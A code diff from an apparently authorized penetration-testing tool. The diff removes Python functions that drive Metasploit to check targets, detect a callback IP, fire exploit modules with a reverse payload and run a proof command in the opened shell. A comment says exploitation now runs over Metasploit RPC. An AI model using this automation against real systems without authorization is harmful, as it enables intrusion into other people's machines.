@@ -363,70 +363,10 @@ def msf_search(cve, timeout=90):
     return mods or None
 
 
-def msf_check(module, host, port, timeout=200):
-    """Run a module's `check` against a target: Metasploit verifies whether the host
-    is exploitable, without launching a payload. Returns {verdict, output} where
-    verdict is vulnerable / safe / unknown, or None if msfconsole is absent."""
-    if not msf_enabled() or not module or not host:
-        return None
-    cmds = [f"use {module}", f"set RHOSTS {host}"]
-    if port:
-        cmds.append(f"set RPORT {port}")
-    cmds.append("check")
-    out = _msf_run_console(cmds, timeout=timeout) or ""
-    low = out.lower()
-    if "the target is vulnerable" in low or "appears to be vulnerable" in low or "is vulnerable" in low:
-        verdict = "vulnerable"
-    elif ("not vulnerable" in low or "not be exploited" in low or "target is safe" in low
-          or "not exploitable" in low):
-        verdict = "safe"
-    else:
-        verdict = "unknown"
-    return {"verdict": verdict, "output": out.strip()}
-
-
-def _detect_lhost(target_host):
-    """Best-effort local IP the target would reach us on: open a UDP socket toward the
-    target and read back the local address the OS would use. No packet is actually sent,
-    so it is silent. Returns the IP string, or None if it cannot be determined."""
-    if not target_host:
-        return None
-    try:
-        import socket
-        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-        try:
-            s.connect((target_host, 9))
-            return s.getsockname()[0]
-        finally:
-            s.close()
-    except Exception:
-        return None
-
-
-_MSF_SESSION_RE = re.compile(r"session \d+ opened", re.I)
-
-
-def msf_exploit(module, host, port, lhost, lport=4444, proof_cmd="id", payload=None, timeout=360):
-    """Launch an exploit module for real against the authorized target. Fires the module
-    with an auto-detected LHOST and a reverse payload, waits for a session, runs one proof
-    command in it, then kills every session so none dangles after the call. Returns
-    {opened, output} or None when Metasploit is absent. This is the loudest thing Prowl does."""
-    if not msf_enabled() or not module or not host or not lhost:
-        return None
-    cmds = [f"use {module}", f"set RHOSTS {host}"]
-    if port:
-        cmds.append(f"set RPORT {port}")
-    cmds += [f"set LHOST {lhost}", f"set LPORT {lport}", "set ExitOnSession false"]
-    if payload:
-        cmds.append(f"set PAYLOAD {payload}")
-    # run -z fires the exploit and backgrounds any session instead of dropping into it.
-    cmds.append("run -z")
-    cmds.append(f"sessions -C {proof_cmd}")   # run the proof command on any shell that opened
-    cmds.append("sessions -K")                # kill all sessions so nothing lingers
-    out = _msf_run_console(cmds, timeout=timeout) or ""
-    low = out.lower()
-    opened = bool(_MSF_SESSION_RE.search(out)) or "command shell session" in low or "meterpreter session" in low
-    return {"opened": opened, "output": out.strip()}
+# Real exploitation (launching a module, keeping the session, running commands in it)
+# is driven over the local Metasploit RPC in msfrpc.py, so a session stays alive between
+# requests and the interface can open an interactive shell. msf_search above stays as the
+# offline correlation index's live fallback.
 
 
 # ---- exploitation correlation index (finding -> Metasploit module) ----
